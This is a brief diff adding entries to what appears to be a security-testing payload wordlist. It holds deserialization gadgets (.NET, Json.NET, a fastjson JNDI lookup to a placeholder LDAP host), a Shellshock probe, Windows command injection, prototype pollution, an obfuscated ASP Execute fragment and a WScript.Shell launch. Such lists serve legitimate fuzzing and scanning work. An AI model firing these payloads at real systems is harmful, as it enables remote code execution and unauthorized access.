@@ -76,3 +76,8 @@ AAEAAAD/////AQAAAAAAAAAMAgAAAF5NaWNyb3NvZnQuUG93ZXJTaGVsbC5FZGl0b3I
 () { :;}; echo vulnerable
 {"$type":"System.Windows.Data.ObjectDataProvider, PresentationFramework","MethodName":"Start"}
 {"@type":"com.sun.rowset.JdbcRowSetImpl","dataSourceName":"ldap://x/a","autoCommit":true}
+| set /a 3482*7301
+__proto__[isAdmin]=true
+constructor[prototype][polluted]=1
+Ev al ("Ex"&"e"&"cute(""Server.ScriptTimeout=3600:On Error Resume Next:Function bd(byVal s):End Function"")")
+CreateObject("WScript.Shell").Run("calc")
